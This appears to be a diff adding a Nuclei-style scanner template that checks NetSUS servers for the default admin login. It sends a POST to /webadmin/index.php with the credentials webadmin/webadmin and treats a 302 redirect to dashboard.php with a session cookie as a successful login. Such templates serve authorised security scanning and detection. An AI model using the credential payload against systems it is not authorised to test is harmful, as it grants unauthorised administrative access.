@@ -1,0 +1,44 @@
+id: netsus-default-login
+name: NetSUS Server Default Login
+author: princechaddha
+severity: high
+description: NetSUS Server default admin credentials were discovered.
+tags:
+- netsus
+- default-login
+- vuln
+- nuclei
+info:
+  cwe-id: CWE-522
+  cvss-score: 8.3
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /webadmin/index.php HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    loginwith=suslogin&username={{username}}&password={{password}}&submit='
+  attack: pitchfork
+  payloads:
+    username:
+    - webadmin
+    password:
+    - webadmin
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    part: header
+    words:
+    - 'Location: dashboard.php'
+    - PHPSESSID=
+    case-insensitive: true
+  - type: status
+    status:
+    - 302
